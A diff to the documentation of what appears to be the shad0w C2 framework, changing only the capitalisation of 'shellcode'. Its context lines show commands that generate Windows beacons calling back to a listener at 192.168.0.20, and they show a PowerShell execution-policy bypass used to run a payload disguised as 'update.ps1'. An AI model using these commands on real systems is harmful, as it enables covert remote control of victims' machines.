@@ -147,7 +147,7 @@ The delay between callbacks that the beacon will make. By default, this is set t
 
 ### Format
 
-The format of the beacon. Currently there are 4 different formats: EXE, DLL, PowerShell and ShellCode. They correspond to exe, dll, psh and raw respectively. This option is set with the -f flag.
+The format of the beacon. Currently there are 4 different formats: EXE, DLL, PowerShell and shellcode. They correspond to exe, dll, psh and raw respectively. This option is set with the -f flag.
 
 ### Output
 
@@ -225,14 +225,14 @@ C:\Users\lee\Downloads>powershell -nop -exec bypass
 PS C:\Users\lee\Downloads>.\update.ps1
 ```
 
-* Generate a secure static beacon in ShellCode format.  
+* Generate a secure static beacon in shellcode format.  
 Size: 661664 bytes
 
 ```
 shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f raw -o update.bin
 ```
 
-* Generate a secure staged beacon in ShellCode format.  
+* Generate a secure staged beacon in shellcode format.  
 Size: 336080 bytes
 
 ```
